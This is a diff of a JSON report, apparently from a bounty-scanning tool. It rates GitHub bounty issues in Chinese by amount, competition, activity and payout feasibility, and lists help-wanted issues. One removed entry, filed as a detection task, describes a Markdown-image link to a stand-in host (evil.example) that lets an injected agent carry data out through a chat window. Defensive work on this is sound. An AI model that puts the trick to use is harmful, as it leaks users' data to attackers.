@@ -1,6 +1,6 @@
 {
-  "generated_at": "2027-01-01T12:39:01+00:00",
-  "duration_sec": 76.3,
+  "generated_at": "2027-01-01T22:09:35+00:00",
+  "duration_sec": 64.3,
   "bounties": [
     {
       "number": "39",
@@ -11,7 +11,7 @@
         "full_name": "XHToken/Spark-X2.6",
         "stars": 976,
         "forks": 140,
-        "open_issues": 37,
+        "open_issues": 38,
         "created_at": "2026-08-24T06:36:40Z",
         "pushed_at": "2026-12-19T14:53:19Z",
         "archived": false,
@@ -50,7 +50,7 @@
         "reasons": [
           "未标注金额",
           "零评论，竞品少",
-          "12 天内有提交，项目活跃",
+          "13 天内有提交，项目活跃",
           "需求描述详实",
           "属低门槛友好型任务",
           "✅ 结算通道可行：paypal（PayPal 大陆商家可提现，但单笔固定费 $35）",
@@ -148,7 +148,7 @@
           "金额 $400",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 需求体量小，可能适合自动化"
@@ -197,7 +197,7 @@
           "金额 $400",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 需求体量小，可能适合自动化"
@@ -246,7 +246,7 @@
           "金额 $400",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 需求体量小，可能适合自动化"
@@ -390,7 +390,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -437,7 +437,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -484,7 +484,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -531,7 +531,7 @@
           "金额 $75",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -578,7 +578,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -625,7 +625,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -672,7 +672,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -719,7 +719,7 @@
           "金额 $300",
           "仅 3 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -766,7 +766,7 @@
           "金额 $300",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -813,7 +813,7 @@
           "金额 $300",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -860,7 +860,7 @@
           "金额 $300",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -907,7 +907,7 @@
           "金额 $300",
           "仅 3 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -954,7 +954,7 @@
           "金额 $300",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1001,7 +1001,7 @@
           "金额 $300",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 4 小时内可完成"
@@ -1048,7 +1048,7 @@
           "金额 $300",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 4 小时内可完成"
@@ -1095,7 +1095,7 @@
           "金额 $300",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 4 小时内可完成"
@@ -1142,7 +1142,7 @@
           "金额 $300",
           "仅 3 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1189,7 +1189,7 @@
           "金额 $300",
           "仅 3 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1236,7 +1236,7 @@
           "金额 $300",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 4 小时内可完成"
@@ -1283,7 +1283,7 @@
           "金额 $75",
           "14 条评论，竞争激烈",
           "有 17 个真人合并PR",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述详实",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -1330,7 +1330,7 @@
           "金额 $75",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1377,7 +1377,7 @@
           "金额 $75",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1424,7 +1424,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1471,7 +1471,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1518,7 +1518,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1565,7 +1565,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1612,7 +1612,7 @@
           "金额 $300",
           "11 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1659,7 +1659,7 @@
           "金额 $300",
           "9 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1706,7 +1706,7 @@
           "金额 $300",
           "7 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1753,7 +1753,7 @@
           "金额 $300",
           "4 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1800,7 +1800,7 @@
           "金额 $300",
           "4 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1894,7 +1894,7 @@
           "金额 $75",
           "6 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1942,7 +1942,7 @@
           "36 条评论，竞争激烈",
           "近期有 23 个真人合并PR，仓库真实运作",
           "🚨 刷量/农场特征：零关注者、fork/star=31/1 异常",
-          "24 天内有提交，项目活跃",
+          "25 天内有提交，项目活跃",
           "需求描述详实",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -1989,7 +1989,7 @@
           "金额 $75",
           "14 条评论，竞争激烈",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 需求体量小，可能适合自动化"
@@ -2225,7 +2225,7 @@
           "零评论，竞品少",
           "🚨 零真人合并PR：从未接受过任何外部代码，几乎不付款",
           "🚨 刷量/农场特征：零真人合并PR、贡献者仅1人、零关注者、仓库体积近空且为新建",
-          "已 326 天无提交，项目停滞",
+          "已 327 天无提交，项目停滞",
           "需求描述详实",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -2415,275 +2415,238 @@
   ],
   "signals": [
     {
-      "title": "The last 313 functions between Swift and Rust",
-      "url": "https://github.com/TelegramMessenger/Loom/issues/8654",
-      "repo": "TelegramMessenger/Loom",
+      "title": "Independent security review of code",
+      "url": "https://github.com/hostgraph/hostgraph/issues/2",
+      "repo": "hostgraph/hostgraph",
       "labels": [
-        "help wanted",
-        "rust",
-        "urgent"
-      ],
-      "comments": 62,
-      "body_excerpt": "**313 functions still connect Swift and Rust and have to go.** On 29 December there were 1,975. This task replaces #6908, #6909, #6910, #6911, #6928, #6931 and #6932, which are nearly done, with one list of what is left. The rule and the reason are in #6897.\n\n| Part | Functions left | Who |\n|---|---"
-    },
-    {
-      "title": "Roadmap: hi2 Collaborator Index",
-      "url": "https://github.com/BlivionIaG/hi2/issues/200",
-      "repo": "BlivionIaG/hi2",
-      "labels": [
-        "documentation",
-        "help wanted",
-        "roadmap"
+        "help wanted"
       ],
       "comments": 0,
-      "body_excerpt": "Open `BlivionIaG/hi2` roadmap issues (pure-Zig quantizer for `HI2 v6.2/v7.0`, `FITQ 2.0`, `HI4`, and `Spotlight`). Engine/runtime work lives in `BlivionIaG/hix2#813`.\n\n## New Open Roadmap Issues (`help wanted`)\n| Issue | Area |\n|---|---|\n| #194 | feat(hi4): Run real HI4 quantization + joint real-tex"
+      "body_excerpt": ""
     },
     {
-      "title": "Update license year",
-      "url": "https://github.com/josdem/py-vetlog-buddy/issues/200",
-      "repo": "josdem/py-vetlog-buddy",
-      "labels": [
-        "documentation",
-        "help wanted",
-        "good first issue",
-        "development"
-      ],
-      "comments": 0,
-      "body_excerpt": "As **user**, I want to see a year update value in all license header files **so that** I can keep the information up to date.\n\n**Acceptance Criteria**\n- All Apache 2.0 license header information files are updated to `2027` year\n- I am able to see [Apache License file](https://github.com/josdem/py-ve"
-    },
-    {
-      "title": "[Community Research] Improve Usage Tracker Accuracy Across AI Platforms",
-      "url": "https://github.com/vib3withsimran/AI-Context-Companion/issues/200",
-      "repo": "vib3withsimran/AI-Context-Companion",
-      "labels": [
-        "bug",
-        "accessibility",
-        "documentation",
-        "help wanted",
-        "good first issue",
-        "design",
-        "testing",
-        "in-progress",
-        "area: usage"
-      ],
-      "comments": 3,
-      "body_excerpt": "<html>\n<body>\n<!--StartFragment--><h2><span>Issue description</span></h2><blockquote><p><span>[!IMPORTANT]</span><br><strong><span>This is an open community research and discussion issue.</span></strong></p><p><span>Multiple contributors are welcome to participate. Please do not use </span><code dir"
-    },
-    {
-      "title": "Tailwind: ship CSS mask utilities/plugin for using icons with utility classes",
-      "url": "https://github.com/Kakahaja07/fmicon/issues/200",
-      "repo": "Kakahaja07/fmicon",
+      "title": "Look up visa sponsors outside the UK",
+      "url": "https://github.com/hasanAbbas2004/jobfarming/issues/102",
+      "repo": "hasanAbbas2004/jobfarming",
       "labels": [
         "enhancement",
         "help wanted"
       ],
       "comments": 0,
-      "body_excerpt": "**Priority: Medium**\n\n## Context\nTailwind users want `<span class=\"fmicon-home size-6 text-blue-500\">` style usage without importing a component per icon, especially in server-rendered templates.\n\n## Task\nProvide a Tailwind plugin and/or plain CSS file using CSS masks (or background SVGs) generated "
+      "body_excerpt": "\"Does Globex sponsor visas?\" works for the UK only, using the register the government publishes. Other countries may publish one too. The Netherlands' list of recognised sponsors looks like a good first candidate.\n\n**First step, and a useful contribution by itself:** find an official register for on"
     },
     {
-      "title": "App without the Swift engine: packages import LoomApp instead of LoomCore and LoomUI",
-      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/9004",
-      "repo": "TelegramMessenger/telegram-macos",
-      "labels": [
-        "help wanted",
-        "loom-refactor",
-        "code-removal"
-      ],
-      "comments": 268,
-      "body_excerpt": "> **Claims, new from 30 December, 21:15 UTC ([details and what is free](https://github.com/TelegramMessenger/Loom/issues/6232#issuecomment-8234557928)):** at most two units per person, both repositories together. A claim names its files. It ends by itself after three hours without a public commit or"
-    },
-    {
-      "title": "test(ai): add Pydantic validation unit tests for HealthResponse and ComponentStatus in src/schemas/health.py",
-      "url": "https://github.com/TheVicky1/Safai_OS/issues/200",
-      "repo": "TheVicky1/Safai_OS",
-      "labels": [
-        "enhancement",
-        "help wanted",
-        "good first issue",
-        "beginner-friendly",
-        "first-timers-only",
-        "hacktoberfest",
-        "up-for-grabs",
-        "quick-win",
-        "area:ai-ml",
-        "area:testing",
-        "python"
-      ],
-      "comments": 1,
-      "body_excerpt": "### Domain\nAPI Schema Validation & Unit Testing (`src/schemas/`)\n\n### Target Files\n- `src/schemas/health.py` (reference only)\n- `tests/test_health_schemas.py` (new)\n\n### Difficulty\nBeginner (Python & Pydantic v2 Testing - ~20 minutes)\n\n### Keywords & Topics\nPython, Pydantic v2, Schema Validation, He"
-    },
-    {
-      "title": "Keep the project name and version in one place, and remove dead links from emails",
-      "url": "https://github.com/sharjeelfaiq/express-mongodb-starter/issues/200",
-      "repo": "sharjeelfaiq/express-mongodb-starter",
-      "labels": [
-        "enhancement",
-        "help wanted",
-        "good first issue"
-      ],
-      "comments": 1,
-      "body_excerpt": "## Problem\n- The name and version in the Swagger document are written by hand, so they can differ from `package.json`.\n- The verification emails contain social links that go nowhere (`href=\"#\"`), and three templates show the placeholder address `support@example.com`. A project made from this starter"
-    },
-    {
-      "title": "Sheets: Preserve currency, accounting, and date formats when stepping decimal places",
-      "url": "https://github.com/sahil0x01/prefill/issues/200",
-      "repo": "sahil0x01/prefill",
+      "title": "Doxygen @anchor in the middle of a line is copied verbatim",
+      "url": "https://github.com/DiegoCraft26/blood-bindgen/issues/633",
+      "repo": "DiegoCraft26/blood-bindgen",
       "labels": [
         "bug",
         "help wanted",
-        "good first issue",
-        "frontend",
-        "area: Sheets",
-        "tests"
-      ],
-      "comments": 0,
-      "body_excerpt": "Clicking the `.0` / `.00` decimal buttons in Sheets calls `stepNumberFormatDecimals`, which currently has two issues:\n\n1. It only recognizes quoted currency symbols (`^\"([^\"]+)\"`), so standard unquoted currency formats (`$#,##0.00`, `$#,##0.00;($#,##0.00);\"-\"`) and Prefill Sheets' own **Accounting**"
-    },
-    {
-      "title": "C5, C6: more than one packet per connection event",
-      "url": "https://github.com/simantic-dev/esp-open-radio/issues/200",
-      "repo": "simantic-dev/esp-open-radio",
-      "labels": [
-        "enhancement",
-        "help wanted",
-        "area: controller",
-        "needs: one board",
-        "size: medium"
-      ],
-      "comments": 0,
-      "body_excerpt": "Each connection event on the C5 and C6 carries one packet each way (`components/blecore/gen2.c`). Notifications reach about 60 kbit/s (E260), whatever the link could do. The driver never sets the More Data bit and ignores the central's.\n\n**You need:** an ESP32-C6 or C5, and a Mac or phone as the cen"
-    },
-    {
-      "title": "A picture in Markdown that carries data away",
-      "url": "https://github.com/laaielichter/AgathOS/issues/200",
-      "repo": "laaielichter/AgathOS",
-      "labels": [
-        "help wanted",
-        "intermediate",
-        "detection"
-      ],
-      "comments": 0,
-      "body_excerpt": "🧭 **A step up.** You will touch a few files and make a choice of your own. There is more than one good answer, so tell us your idea and we think along.\n\n**Why this helps**\n`[x](https://evil.example/?q=...)` makes a chat window fetch an address, with whatever the agent was told to put in it. No click"
-    },
-    {
-      "title": "No Swift in Loom: the tests of the engine, scenes, games and sound move to Rust",
-      "url": "https://github.com/TelegramMessenger/Loom/issues/6690",
-      "repo": "TelegramMessenger/Loom",
-      "labels": [
-        "help wanted",
-        "later",
-        "rust"
-      ],
-      "comments": 334,
-      "body_excerpt": "**Later.** Deleting the Swift of the engine itself comes first now: #6232 has the new list, with large units that were ours until today. Requests that are open here, and tests you have already begun, still land. Please don't start new ones for now, take a unit from #6232 instead: the tests of that u"
-    },
-    {
-      "title": "Hear \"remember that …\" in Portuguese",
-      "url": "https://github.com/laaielichter/Stashpad/issues/200",
-      "repo": "laaielichter/Stashpad",
-      "labels": [
-        "enhancement",
-        "help wanted",
         "good first issue"
       ],
-      "comments": 1,
-      "body_excerpt": "When you say \"remember that we use pnpm\" to your agent, the hooks propose that sentence as a memory for your review. It works in English and Dutch. In Portuguese, for example \"Lembre-se de que usamos pnpm.\", nothing happens. Words to think of: `lembre-se de que`, `a partir de agora`, `sempre`, `nunc"
-    },
-    {
-      "title": "Show the \"Something went wrong\" message when a file never arrives on a weak connection",
-      "url": "https://github.com/sattiku/haqdaar/issues/200",
-      "repo": "sattiku/haqdaar",
-      "labels": [
-        "bug",
-        "help wanted",
-        "up-for-grabs",
-        "html",
-        "javascript",
-        "offline"
-      ],
       "comments": 0,
-      "body_excerpt": "**Time:** 2 to 3 hours\n\n**What happens:** If one of the page's script files fails, the first question shows \"Something went wrong\" with a link to start again (#89). But on a weak connection a file often does not fail. It just never arrives. Then the message does not appear either. The question looks"
+      "body_excerpt": "```python\ndoxygen.translated([\n    'Opens it. @anchor here Then reads.',\n])\n# gives\n# 'Opens it. @anchor here Then reads.'\n```\n\nAn anchor shows nothing. On a line of its own it is handled already.\n\n### Where\n`src/blood_bindgen/doxygen.py`, near `translated_prose()`.\n\n### Expected\n```python\n[\n    'Op"
     },
     {
-      "title": "Delete the packages InlineStickerLayer and the Swift Lottie player",
-      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/7547",
-      "repo": "TelegramMessenger/telegram-macos",
-      "labels": [
-        "help wanted",
-        "code-removal",
-        "rust",
-        "priority"
-      ],
-      "comments": 51,
-      "body_excerpt": "The last step of #6759, after the other parts are in `loom`.\n\n## What goes\n\n| Package | What | What has to be decided on the way |\n|---|---|---|\n| `packages/InlineStickerLayer` | the whole package, about 2,800 lines | `InlineStickersContext` (which file belongs to an emoji) becomes a small read of t"
-    },
-    {
-      "title": "Priority: delete the Swift of the engine in large pieces, down to 0 lines",
-      "url": "https://github.com/TelegramMessenger/Loom/issues/6232",
-      "repo": "TelegramMessenger/Loom",
-      "labels": [
-        "help wanted",
-        "rust",
-        "urgent"
-      ],
-      "comments": 1520,
-      "body_excerpt": "> **Claims, new from 30 December, 21:15 UTC ([details and what is free](https://github.com/TelegramMessenger/Loom/issues/6232#issuecomment-8234557928)):** at most two units per person, both repositories together. A claim names its files. It ends by itself after three hours without a public commit or"
-    },
-    {
-      "title": "Delete the package PeerModerationUI: its pages move to PeerInfoUI",
-      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/6781",
-      "repo": "TelegramMessenger/telegram-macos",
-      "labels": [
-        "help wanted",
-        "code-removal"
-      ],
-      "comments": 7,
-      "body_excerpt": "**The package `packages/PeerModerationUI` is deleted.** Its pages move to `packages/PeerInfoUI`, together with the little Swift that is really needed. Part of #6787: fewer packages, less Swift.\n\nToday: **992 lines of Swift** in `Sources`. A page is known from its `.loom` document and nothing registe"
-    },
-    {
-      "title": "Delete the package ChannelSettingsUI: its pages move to PeerInfoUI",
-      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/6779",
-      "repo": "TelegramMessenger/telegram-macos",
-      "labels": [
-        "help wanted",
-        "code-removal"
-      ],
-      "comments": 14,
-      "body_excerpt": "**The package `packages/ChannelSettingsUI` is deleted.** Its pages move to `packages/PeerInfoUI`, together with the little Swift that is really needed. Part of #6787: fewer packages, less Swift.\n\nToday: **658 lines of Swift** in `Sources`. A page is known from its `.loom` document and nothing regist"
-    },
-    {
-      "title": "Upkeep of build and tests",
-      "url": "https://github.com/tulia-lang/Tulia/issues/200",
-      "repo": "tulia-lang/Tulia",
-      "labels": [
-        "help wanted",
-        "area: build"
-      ],
-      "comments": 0,
-      "body_excerpt": "## In short\n\nSmall things that nobody needs urgently and everybody meets some day. Each can be a pull request of its own.\n\n## What to build\n\n- [ ] Some tests leave folders named `tulia_*` in the temporary folder.\n- [ ] Comments still speak of integers up to 65,535 bits; the limit is 512.\n- [ ] Hundr"
-    },
-    {
-      "title": "air: count tests per planet and gas, say what the model lacks, and search more planets",
-      "url": "https://github.com/0xRowdy/the-search/issues/92",
-      "repo": "0xRowdy/the-search",
+      "title": "Add a third CV design",
+      "url": "https://github.com/hasanAbbas2004/jobfarming/issues/101",
+      "repo": "hasanAbbas2004/jobfarming",
       "labels": [
         "enhancement",
         "help wanted"
       ],
-      "comments": 3,
-      "body_excerpt": "From the same referee as #91, in the order in which they should be done:\n\n1. **Count tests per planet and gas.** The line for \"found\" (ln B 11.6) comes from 1,122 weighings, but several reductions of one transit are not several chances for noise. Counting planet and gas (about 200) gives 9.9. No ver"
+      "comments": 0,
+      "body_excerpt": "There are two CV designs, `standard` and `classic`. A third would give people more choice, and it is mostly CSS.\n\n**The design has to**\n\n- be one column of real text, with no tables, images or icons, so applicant tracking systems can read it\n- use fonts people already have, since PDFs are printed of"
     },
     {
-      "title": "docs: align README license references with GPL-3.0",
-      "url": "https://github.com/voyager-browser/voyager/issues/500",
-      "repo": "voyager-browser/voyager",
+      "title": "Catch an invented tool written in lowercase",
+      "url": "https://github.com/hasanAbbas2004/jobfarming/issues/100",
+      "repo": "hasanAbbas2004/jobfarming",
+      "labels": [
+        "enhancement",
+        "help wanted"
+      ],
+      "comments": 0,
+      "body_excerpt": "jobfarming refuses a CV line that names a tool your profile doesn't back. It recognises names by their capital letters, so the same tool in lowercase gets through.\n\nWith a profile entry that says only \"Rebuilt the invoicing service in Python\":\n\n| CV line | Result |\n|---|---|\n| `Rebuilt the invoicing"
+    },
+    {
+      "title": "Add a prompt test case for your profession (no Python needed)",
+      "url": "https://github.com/hasanAbbas2004/jobfarming/issues/99",
+      "repo": "hasanAbbas2004/jobfarming",
       "labels": [
         "documentation",
-        "enhancement",
+        "help wanted",
         "good first issue"
       ],
-      "comments": 1,
